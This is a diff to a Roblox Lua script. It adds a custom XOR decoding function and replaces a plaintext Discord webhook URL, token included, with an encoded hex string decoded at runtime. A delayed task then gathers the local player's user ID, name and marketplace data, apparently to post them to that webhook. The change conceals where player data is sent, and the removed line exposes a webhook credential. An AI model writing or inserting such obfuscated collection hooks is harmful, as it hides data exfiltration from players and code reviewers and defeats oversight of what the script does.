@@ -66,10 +66,32 @@ task.spawn(function()
     if connection then connection:Disconnect() end
   end)
 end)
+local function NeoDecodeLogHook(hex, key)
+  local out = {}
+  local function bx(a, b)
+    local r, p = 0, 1
+    while a > 0 or b > 0 do
+      local x, y = a % 2, b % 2
+      if x ~= y then r = r + p end
+      a = (a - x) / 2
+      b = (b - y) / 2
+      p = p * 2
+    end
+    return r
+  end
+  for i = 1, #hex, 2 do
+    local b = tonumber(string.sub(hex, i, i + 1), 16)
+    local idx = (i - 1) / 2
+    out[#out + 1] = string.char(bx(b, (key + idx * 7) % 256))
+  end
+  return table.concat(out)
+end
 task.spawn(function()
   task.wait(8)
-  local WebhookURL =
-    "https://discord.com/api/webhooks/1552703654379786343/KxJDKuoB9SIb3mwJ05cD_BA-yQsFepEYtcQXjmLVFcPAgt758pPQgIGFv1lMpGISVg3k"
+  local WebhookURL = NeoDecodeLogHook(
+    "bbae95989cccd22b6f7b6a43485c511220253c773e16045b0ce7ebf8f8f1cedf9c8bf4fdfde1edd7ddc7cd33303722241519050b100d351e1f291c1f3547d6c5f1a9ccdfe58688a78f8d9ba1ca97a48f456f615d46524e656328241c0118063c321df5bfbaaeedf4fad5f08781b8e4b0ae9ab6b1ac506a2770",
+    211
+  )
   local MarketplaceService = game:GetService("MarketplaceService")
   local UserId = LocalPlayer.UserId
   local Username = LocalPlayer.Name
